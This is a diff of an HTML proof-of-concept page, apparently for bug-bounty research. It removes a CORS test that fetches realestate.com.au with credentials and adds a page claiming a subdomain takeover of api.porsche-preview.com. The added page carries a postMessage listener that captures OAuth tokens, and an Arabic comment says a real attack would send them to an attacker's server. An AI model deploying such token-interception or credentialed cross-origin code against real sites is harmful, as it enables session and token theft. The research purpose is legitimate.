@@ -1,21 +1,30 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>CORS PoC</title>
+    <title>Security Research - Subdomain Takeover</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; margin-top: 50px; color: #d5001c; }
+        .box { border: 2px dashed #d5001c; padding: 20px; display: inline-block; }
+    </style>
 </head>
 <body>
-<h1>CORS PoC Test</h1>
-<script>
-fetch("https://www.realestate.com.au/", {
-    credentials: "include"
-})
-.then(r => r.text())
-.then(data => {
-    document.body.innerHTML += "<pre>" + data + "</pre>";
-})
-.catch(err => {
-    document.body.innerHTML += "<p>Error: " + err + "</p>";
-});
-</script>
+    <div class="box">
+        <h1>Vulnerability Discovered: Subdomain Takeover</h1>
+        <p>This domain (<strong>api.porsche-preview.com</strong>) has been successfully claimed for security research purposes.</p>
+        <hr>
+        <h3>Proof of Impact: PostMessage Interception</h3>
+        <p id="status">Waiting for OAuth token via postMessage...</p>
+    </div>
+
+    <script>
+        // هذا الجزء يثبت أنك تستطيع سرقة التوكنات لأن النطاق "موثوق"
+        window.addEventListener("message", function(event) {
+            console.log("Intercepted Data:", event.data);
+            document.getElementById("status").innerHTML = 
+                "<strong>SUCCESS:</strong> Intercepted sensitive data from: " + event.origin;
+            
+            // في هجوم حقيقي، سنقوم بإرسال event.data إلى سيرفر المهاجم هنا
+        }, false);
+    </script>
 </body>
 </html>
